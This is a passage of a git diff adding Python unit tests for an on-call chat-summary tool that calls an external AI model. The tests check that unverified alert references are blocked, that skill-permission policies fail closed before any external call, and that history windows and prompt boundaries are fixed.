++            patch.object(ai.core, "log", Mock()),
++            patch.object(ai, "ALERT_REFERENCE_CHAT_ID", "oc_alert_fixture0000000000000000"),
++        ]
++        if fetch_alert:
++            patches.append(patch.object(ai, "_fetch_alert_references",
++                                         return_value=("", alert_result)))
++        for p in patches:
++            p.start()
++        old_history = ai.history_mod
++        ai.history_mod = None
++        try:
++            rc = ai.analyze(args, 0.0, runner or Mock(), "oc_x", "值班号",
++                            "key", {"ticket_no": "IT-1"})
++            return rc, captured
++        finally:
++            ai.history_mod = old_history
++            for p in reversed(patches):
++                p.stop()
++
++    def _summary_path(self):
++        return self.root / "key_summary.md"
++
++    def test_blocked_reference_prevents_summary_persist(self):
++        result = ai.ahw.ReferenceResult(
++            accepted=[],
++            rejected=[{"message_id": "om_rej1", "reason": "not_directly_relevant"}])
++        rc, _ = self._drive_analyze("结论：[alert-ref:om_rej1] 相关。", result)
++        self.assertEqual(rc, 11)
++        self.assertFalse(self._summary_path().exists())
++
++    def test_approved_reference_summary_is_persisted(self):
++        result = ai.ahw.ReferenceResult(
++            accepted=[{"message_id": "om_acc1"}], rejected=[])
++        rc, _ = self._drive_analyze("结论：[alert-ref:om_acc1] 已核对。", result)
++        self.assertEqual(rc, 0)
++        self.assertTrue(self._summary_path().exists())
++        self.assertIn("om_acc1", self._summary_path().read_text(encoding="utf-8"))
++
++    def test_retrieval_pushes_start_end_to_cli(self):
++        self.write({"alert_history_days": 7})
++        calls = []
++
++        class FakeRunner:
++            def call(self, cmd):
++                calls.append(list(cmd))
++                return {"data": {"messages": []}}
++
++        with patch.object(ai, "ALERT_REFERENCE_CHAT_ID", "oc_alert_fixture0000000000000000"):
++            block, result = ai._fetch_alert_references(
++                FakeRunner(), "oc_x", "聊天记录", {"ticket_no": "IT-1"}, 7, now=0.0)
++        self.assertIsNotNone(result)
++        alert_cmd = next(c for c in calls if any("chat-messages-list" in x for x in c))
++        self.assertIn("--start", alert_cmd)
++        self.assertIn("--end", alert_cmd)
++
++    def test_analyze_passes_resolved_days_into_fetch(self):
++        self.write({"alert_history_days": 7})
++        captured = {}
++
++        def fake_fetch(runner, chat_id, chat_text, ticket, days, now=None):
++            captured["days"] = days
++            return "", None
++
++        args = argparse.Namespace(
++            model="M", dry_run=False, no_session=True, no_ocr=True, limit=0,
++            since=None, page_size=50, task_key=None, raw=False, timeout=30)
++        patches = [
++            patch.object(ai, "load_stage2_messages", return_value=[]),
++            patch.object(ai.core, "fetch_chat_messages", return_value=[]),
++            patch.object(ai, "render_chat", return_value="聊天记录"),
++            patch.object(ai, "load_sessions", return_value={}),
++            patch.object(ai, "session_state", return_value=(None, False)),
++            patch.object(ai, "run_doubao",
++                         side_effect=lambda *a, **k: types.SimpleNamespace(
++                             returncode=0, stdout="plain 结论。", stderr="")),
++            patch.object(ai.core, "ONCALL_DIR", str(self.root)),
++            patch.object(ai.core, "log", Mock()),
++            patch.object(ai, "_fetch_alert_references", side_effect=fake_fetch),
++        ]
++        for p in patches:
++            p.start()
++        old_history = ai.history_mod
++        ai.history_mod = None
++        try:
++            rc = ai.analyze(args, 0.0, Mock(), "oc_x", "值班号", "key",
++                            {"ticket_no": "IT-1"})
++        finally:
++            ai.history_mod = old_history
++            for p in reversed(patches):
++                p.stop()
++        self.assertEqual(rc, 0)
++        self.assertEqual(captured["days"], 7)
++
++
++class EmptyPoolGateTests(unittest.TestCase):
++    """空 ReferenceResult（fetch 不可读 / 无召回）的 helper 层判定：未知告警引用与
++    告警群链接必须拒绝；本单自己的裸消息 ID / 墙钟时间与非告警群链接不误伤。
++
++    这里只验 helper 纯函数行为；运行时 None 结果补空池跑 gate 的链路见
++    ResultNoneRuntimeGateTests。
++    """
++
++    ALERT_CHAT = "oc_alert_fixture0000000000000000"
++
++    def _gate(self, text):
++        return ai.ahw.gate_summary(text, ai.ahw.ReferenceResult(),
++                                   alert_chat_id=self.ALERT_CHAT,
++                                   section_heading="告警参考来源")
++
++    def test_unknown_alert_ref_in_empty_pool_blocked(self):
++        gate = self._gate("## 五、告警参考来源\n[alert-ref:om_nope] 相关。")
++        self.assertFalse(gate["ok"])
++        self.assertTrue(any(b["reason"] == "not_in_context" for b in gate["blocked"]))
++
++    def test_unknown_alert_group_link_blocked(self):
++        gate = self._gate(
++            "## 五、告警参考来源\n告警链接：https://example.cn/%s/om_nope" % self.ALERT_CHAT)
++        self.assertFalse(gate["ok"])
++        self.assertTrue(any(b["reason"] == "not_in_context" for b in gate["blocked"]))
++
++    def test_own_message_id_time_and_other_link_not_flagged(self):
++        gate = self._gate(
++            "本单 om_own123 于 2026-11-24 10:00:00+08:00 反馈；"
++            "公网参考 https://blog.example.cn/topic-x")
++        self.assertTrue(gate["ok"], gate["blocked"])
++        self.assertEqual(gate["blocked"], [])
++
++
++class SkillRuntimeGuardTests(ModelConfigFixture, unittest.TestCase):
++    """[] / requested / 非法描述符必须在 spawn 外部 CLI 之前 fail-closed。
++
++    断言：不创建 runner、不解析 target、不进入 analyze、
++    不调用 run_doubao、不写 session、不产生 summary 落盘。
++    """
++
++    def _drive_main(self, skill_value):
++        captured = {}
++        if skill_value is not None:
++            self.write({"allowed_skills": skill_value})
++        else:
++            self.write({})
++        cfg.load_local.cache_clear()
++        importlib.reload(ai)
++
++        def fake_analyze(*a, **k):
++            captured["analyze"] = True
++            return 0
++
++        patches = [
++            patch.object(ai.core, "LarkRunner",
++                         Mock(side_effect=AssertionError("runner 不应在守卫前被实例化"))),
++            patch.object(ai, "resolve_target",
++                         Mock(side_effect=AssertionError("target 不应在守卫前被解析"))),
++            patch.object(ai, "task_key", return_value="ai_test"),
++            patch.object(ai, "task_lock", lambda *a, **k: nullcontext()),
++            patch.object(ai, "completed_report", return_value=None),
++            patch.object(ai, "analyze", side_effect=fake_analyze),
++            patch.object(ai, "save_sessions",
++                         Mock(side_effect=AssertionError("守卫前不应写 session"))),
++            patch.object(ai, "record_completed", Mock()),
++            patch.object(ai.core, "log", Mock()),
++        ]
++        for p in patches:
++            p.start()
++        try:
++            with patch.object(ai, "run_doubao") as run_doubao, \
++                 patch.object(sys, "argv", ["oncall_ai_summary.py"]):
++                rc = ai.main()
++            return rc, captured, run_doubao
++        finally:
++            for p in reversed(patches):
++                p.stop()
++
++    def test_deny_all_does_not_spawn_external_call(self):
++        rc, captured, run_doubao = self._drive_main([])
++        self.assertEqual(rc, 12)
++        self.assertNotIn("analyze", captured)
++        run_doubao.assert_not_called()
++        self.assertFalse((self.root / "key_summary.md").exists())
++
++    def test_requested_does_not_spawn_external_call(self):
++        rc, captured, run_doubao = self._drive_main([{
++            "name": "switch-mcp", "purpose": "只读核对",
++            "allowed_actions": ["lookup"], "mode": "read_only"}])
++        self.assertEqual(rc, 12)
++        self.assertNotIn("analyze", captured)
++        run_doubao.assert_not_called()
++        self.assertFalse((self.root / "key_summary.md").exists())
++
++    def test_invalid_skill_config_fails_code1_without_external_call(self):
++        # 配置层非法技能描述符：解析即拒绝，不创建 runner、不进入 AI 链路。
++        rc, captured, run_doubao = self._drive_main([{
++            "name": "switch-mcp", "purpose": 123,
++            "allowed_actions": ["lookup"], "mode": "read_only"}])
++        self.assertEqual(rc, 1)
++        self.assertNotIn("analyze", captured)
++        run_doubao.assert_not_called()
++
++
++class ResultNoneRuntimeGateTests(ModelConfigFixture, unittest.TestCase):
++    """fetch 失败返回 None 时，未知告警引用仍必须被拒；本单 times/ID 不受影响。"""
++
++    def _drive_analyze(self, answer):
++        captured = {}
++
++        def fake_run(cmd, timeout, key):
++            captured["cmd"] = cmd
++            return types.SimpleNamespace(returncode=0, stdout=answer, stderr="")
++
++        args = argparse.Namespace(
++            model="M", dry_run=False, no_session=True, no_ocr=True, limit=0,
++            since=None, page_size=50, task_key=None, raw=False, timeout=30)
++        patches = [
++            patch.object(ai, "load_stage2_messages", return_value=[]),
++            patch.object(ai.core, "fetch_chat_messages", return_value=[]),
++            patch.object(ai, "render_chat", return_value="聊天记录"),
++            patch.object(ai, "load_sessions", return_value={}),
++            patch.object(ai, "session_state", return_value=(None, False)),
++            patch.object(ai, "run_doubao", side_effect=fake_run),
++            patch.object(ai.core, "ONCALL_DIR", str(self.root)),
++            patch.object(ai.core, "log", Mock()),
++            patch.object(ai, "ALERT_REFERENCE_CHAT_ID", self.ALERT_CHAT),
++            patch.object(ai, "_fetch_alert_references", return_value=("（暂不可读）", None)),
++        ]
++        for p in patches:
++            p.start()
++        old_history = ai.history_mod
++        ai.history_mod = None
++        try:
++            rc = ai.analyze(args, 0.0, Mock(), "oc_x", "值班号", "key",
++                            {"ticket_no": "IT-1"})
++            return rc, captured
++        finally:
++            ai.history_mod = old_history
++            for p in reversed(patches):
++                p.stop()
++
++    ALERT_CHAT = "oc_alert_fixture0000000000000000"
++
++    def test_none_result_blocks_unknown_alert_ref(self):
++        rc, _ = self._drive_analyze("结论：[alert-ref:om_nope] 相关。")
++        self.assertEqual(rc, 11)
++        self.assertFalse((self.root / "key_summary.md").exists())
++
++    def test_none_result_blocks_unknown_alert_group_link(self):
++        ans = "## 五、告警参考来源\n告警链接：https://example.cn/%s/om_nope" % self.ALERT_CHAT
++        rc, _ = self._drive_analyze(ans)
++        self.assertEqual(rc, 11)
++        self.assertFalse((self.root / "key_summary.md").exists())
++
++
++class T0FixedWindowTests(ModelConfigFixture, unittest.TestCase):
++    """滚动窗口必须以本次运行 t0 固定 [start, t0]，不随调用时刻漂移。"""
++
++    def test_window_end_uses_fixed_now(self):
++        fixed_t0 = 1_700_000_000.0
++        captured = {}
++
++        class FakeRunner:
++            def call(self, cmd):
++                return {"data": {"messages": []}}
++
++        original_build_window = ai.ahw.build_window
++
++        def fake_build_window(chat_id, days=None, now=None, **k):
++            captured["now"] = now
++            return original_build_window(chat_id, days=days, now=now)
++
++        with patch.object(ai, "ALERT_REFERENCE_CHAT_ID", "oc_alert_fixture0000000000000000"), \
++             patch.object(ai.ahw, "build_window", side_effect=fake_build_window):
++            ai._fetch_alert_references(FakeRunner(), "oc_x", "聊天记录",
++                                       {"ticket_no": "IT-1"}, 7, now=fixed_t0)
++        self.assertEqual(captured["now"], fixed_t0)
++
++    def test_analyze_passes_runtime_t0_into_fetch_now(self):
++        # 链路：analyze 运行时 t0 必须作为 now 传入 fetch，而不是在 fetch 内另取 time.time()。
++        fixed_t0 = 1_700_000_000.0
++        captured = {}
++
++        def fake_fetch(runner, chat_id, chat_text, ticket, days, now=None):
++            captured["now"] = now
++            return "", ai.ahw.ReferenceResult()
++
++        args = argparse.Namespace(
++            model="M", dry_run=True, no_session=True, no_ocr=True, limit=0,
++            since=None, page_size=50, task_key=None, raw=False, timeout=30)
++        patches = [
++            patch.object(ai, "load_stage2_messages", return_value=[]),
++            patch.object(ai.core, "fetch_chat_messages", return_value=[]),
++            patch.object(ai, "render_chat", return_value="聊天记录"),
++            patch.object(ai.prompt_builder, "build_prompt", return_value="prompt"),
++            patch.object(ai.core, "ONCALL_DIR", str(self.root)),
++            patch.object(ai.core, "log", Mock()),
++            patch.object(ai, "_fetch_alert_references", side_effect=fake_fetch),
++        ]
++        for p in patches:
++            p.start()
++        old_history = ai.history_mod
++        ai.history_mod = None
++        try:
++            ai.analyze(args, fixed_t0, Mock(), "oc_x", "值班号", "key",
++                       {"ticket_no": "IT-1"})
++        finally:
++            ai.history_mod = old_history
++            for p in reversed(patches):
++                p.stop()
++        self.assertEqual(captured["now"], fixed_t0)
++
++    def test_window_range_anchored_to_fixed_now(self):
++        fixed = 1_700_000_000.0
++        window = ai.ahw.build_window("oc_x", days=3, now=fixed)
++        self.assertEqual(window.end_epoch, fixed)
++        self.assertEqual(window.start_epoch, fixed - 3 * 86400)
++
++
++class DiagSkillGuardTests(ModelConfigFixture, unittest.TestCase):
++    """diag 技能策略预检：legacy 保留旧 AI；deny_all / requested 在模型/登录探测前 fail-closed。"""
++
++    def test_legacy_allows_existing_ai_chain(self):
++        self.write({})
++        r = diag.check_skill_policy()
++        self.assertEqual(r.exit_code, diag.EXIT_OK)
++        self.assertIn(r.status, ("ok", "warn"))
++
++    def test_deny_all_fails_with_skill_code_before_model_probe(self):
++        self.write({"allowed_skills": []})
++        r = diag.check_skill_policy()
++        self.assertEqual(r.exit_code, diag.EXIT_SKILL)
++        self.assertEqual(r.status, "fail")
++
++    def test_requested_fails_with_skill_code_before_model_probe(self):
++        self.write({"allowed_skills": [{
++            "name": "switch-mcp", "purpose": "站点交换机只读核对",
++            "allowed_actions": ["lookup"], "mode": "read_only"}]})
++        r = diag.check_skill_policy()
++        self.assertEqual(r.exit_code, diag.EXIT_SKILL)
++        self.assertEqual(r.status, "fail")
++
++    def test_skill_failure_short_circuits_before_doubao_model_check(self):
++        # 编排顺序：skill 预检 fail 后必须直接返回，不进入 check_doubao_model 探测。
++        self.write({"allowed_skills": []})
++        ok = diag.Check("前置", "ok", "", diag.EXIT_OK)
++        with patch.object(diag, "check_config", return_value=ok), \
++             patch.object(diag, "check_deps", return_value=ok), \
++             patch.object(diag, "check_lark_identity", return_value=ok), \
++             patch.object(diag, "check_doubao_model", Mock()) as model_check:
++            code, _ = diag.run_preflight()
++        self.assertEqual(code, diag.EXIT_SKILL)
++        model_check.assert_not_called()
++
++
++class MissingHelperGuardTests(ModelConfigFixture, unittest.TestCase):
++    """alert_history_window 缺失时，main 必须非零退出，不创建 runner/不取票/不调 CLI。"""
++
++    def test_missing_ahw_returns_13_without_external_call(self):
++        self.write({})
++        cfg.load_local.cache_clear()
++        importlib.reload(ai)
++        patches = [
++            patch.object(ai.core, "LarkRunner",
++                         Mock(side_effect=AssertionError("runner 不应在守卫前实例化"))),
++            patch.object(ai, "resolve_target",
++                         Mock(side_effect=AssertionError("target 不应在守卫前解析"))),
++            patch.object(ai, "ahw", None),
++            patch.object(ai.core, "log", Mock()),
++        ]
++        for p in patches:
++            p.start()
++        try:
++            with patch.object(ai, "run_doubao") as run_doubao, \
++                 patch.object(sys, "argv", ["oncall_ai_summary.py"]):
++                rc = ai.main()
++        finally:
++            for p in reversed(patches):
++                p.stop()
++        self.assertEqual(rc, 13)
++        run_doubao.assert_not_called()
++
++
++class ContinuePromptBoundaryTests(ModelConfigFixture, unittest.TestCase):
++    """超时续写复用既有会话（--resume 保留），但提示词必须带上本轮窗口与告警引用边界。"""
++
++    def test_resume_prompt_carries_window_and_alert_boundary(self):
++        fixed_t0 = 1_700_000_000.0
++        captured = {}
++
++        def fake_run(cmd, timeout, key):
++            captured["cmd"] = list(cmd)
++            return types.SimpleNamespace(returncode=0, stdout="plain 结论。", stderr="")
++
++        args = argparse.Namespace(
++            model="M", dry_run=False, no_session=True, no_ocr=True, limit=0,
++            since=None, page_size=50, task_key=None, raw=False, timeout=30)
++        accepted = ai.ahw.ReferenceResult(accepted=[{"message_id": "om_acc1"}], rejected=[])
++        patches = [
++            patch.object(ai, "load_stage2_messages", return_value=[]),
++            patch.object(ai.core, "fetch_chat_messages", return_value=[]),
++            patch.object(ai, "render_chat", return_value="聊天记录"),
++            patch.object(ai, "load_sessions", return_value={}),
++            patch.object(ai, "session_state", return_value=("sid1", True)),
++            patch.object(ai, "run_doubao", side_effect=fake_run),
++            patch.object(ai.core, "ONCALL_DIR", str(self.root)),
++            patch.object(ai.core, "log", Mock()),
++            patch.object(ai, "_fetch_alert_references",
++                         return_value=("告警段落 om_acc1", accepted)),
++        ]
++        for p in patches:
++            p.start()
++        old_history = ai.history_mod
++        ai.history_mod = None
++        try:
++            rc = ai.analyze(args, fixed_t0, Mock(), "oc_x", "值班号", "key",
++                            {"ticket_no": "IT-1"})
++        finally:
++            ai.history_mod = old_history
++            for p in reversed(patches):
++                p.stop()
++        self.assertEqual(rc, 0)
++        cmd = captured["cmd"]
++        self.assertIn("--resume", cmd)
++        prompt = cmd[cmd.index("-p") + 1]
++        import datetime as _dt
++        now_str = _dt.datetime.fromtimestamp(fixed_t0).strftime("%Y-%m-%d %H:%M")
++        self.assertIn(now_str, prompt)
++        self.assertIn("滚动 3 天", prompt)
++        self.assertIn("告警只能引用本轮已提供", prompt)
++
++
++def types_run(rc, stdout, stderr):
++    return types.SimpleNamespace(returncode=rc, stdout=stdout, stderr=stderr)
++if __name__ == "__main__":
++    unittest.main()
+diff --git a/test_prompt_builder.py b/test_prompt_builder.py
+new file mode 100644
+index 0000000..2681218
+--- a/test_prompt_builder.py
++++ b/test_prompt_builder.py
+@@ -0,0 +1,90 @@
++#!/usr/bin/env python3
++"""prompt_builder 纯函数离线测试：不联网、不读凭证、不启动子进程。"""
++import datetime
++import unittest
++
++import prompt_builder as pb
++
++
++class PromptBuilderTests(unittest.TestCase):
++    def test_sections_fixed_order_and_ids(self):
++        sec = pb.build_prompt_sections(chat_text="err")
++        self.assertEqual([s["id"] for s in sec], list(pb.SECTION_IDS))
++        for s in sec:
++            self.assertTrue(s["title"] and s["body"])
++
++    def test_empty_skills_is_deny_all_not_enforced(self):
++        text = pb.build_prompt(chat_text="x", skills=[])
++        self.assertIn("显式拒绝全部技能", text)
++        self.assertNotIn("已在执行层封死", text)
++
++    def test_legacy_skills_states_no_permission_guarantee(self):
++        text = pb.build_prompt(chat_text="x", skills=None)
++        self.assertIn("legacy", text)
++        self.assertIn("未声明权限保障", text)
++
++    def test_configured_skill_renders_purpose_and_read_only(self):
++        skills = [{"name": "switch-mcp", "purpose": "站点交换机只读核对",
++                   "allowed_actions": ["display"], "mode": "read_only"}]
++        text = pb.build_prompt(chat_text="x", skills=skills)
++        self.assertIn("switch-mcp", text)
++        self.assertIn("display", text)
++        self.assertIn("read_only", text)
++        self.assertIn("enforced=false", text)
++
++    def test_history_window_boundary_is_rolling(self):
++        now = datetime.datetime(2026, 11, 25, 12, 0)
++        sec = pb.build_prompt_sections(chat_text="x", history_days=3, now=now)
++        window = next(s for s in sec if s["id"] == "history_window")
++        self.assertIn("2026-11-22 12:00", window["body"])
++        self.assertIn("2026-11-25 12:00", window["body"])
++
++    def test_placeholder_alert_chat_skips_alert_query(self):
++        for placeholder in ("", "oc_", "YOUR_CHAT", "替换"):
++            sec = pb.build_prompt_sections(chat_text="x", alert_reference_chat_id=placeholder)
++            alert = next(s for s in sec if s["id"] == "alert_reference")
++            self.assertIn("跳过告警检索", alert["body"])
++
++    def test_history_days_validation(self):
++        for bad in (0, 31, "3", None):
++            with self.assertRaises(ValueError):
++                pb.build_prompt_sections("x", history_days=bad)
++
++    def test_skills_must_be_list_and_have_name(self):
++        with self.assertRaises(ValueError):
++            pb.build_prompt_sections("x", skills="not-a-list")
++        with self.assertRaises(ValueError):
++            pb.build_prompt_sections("x", skills=[{"purpose": "no-name"}])
++
++    def test_render_and_build_prompt_are_same_sections(self):
++        kwargs = {"chat_text": "x", "history_block": "h", "model": "m"}
++        sec = pb.build_prompt_sections(**kwargs)
++        self.assertEqual(pb.render_sections(sec), pb.build_prompt(**kwargs))
++
++    def test_policy_view_legacy_allows_ai_but_no_enforcement(self):
++        policy = pb._normalize_policy({"state": "legacy"}, None)
++        self.assertFalse(policy["execution_supported"])
++        self.assertTrue(policy["ai_execution_allowed"])
++
++    def test_policy_view_non_legacy_blocks_whole_ai(self):
++        for state in ("deny_all", "requested"):
++            policy = pb._normalize_policy({"state": state}, None)
++            self.assertFalse(policy["execution_supported"])
++            self.assertFalse(policy["ai_execution_allowed"])
++
++    def test_builder_rejects_read_write_bad_purpose_and_dup_actions(self):
++        base = {"name": "switch-mcp", "purpose": "只读核对",
++                "allowed_actions": ["lookup"], "mode": "read_only"}
++        for bad in (
++            dict(base, mode="read_write"),
++            dict(base, purpose=""),
++            dict(base, purpose="a\t\nb"),
++            dict(base, allowed_actions=[]),
++            dict(base, allowed_actions=["lookup", "lookup"]),
++        ):
++            with self.assertRaises(ValueError):
++                pb.build_prompt_sections("x", skills=[bad])
++
++
++if __name__ == "__main__":
++    unittest.main()
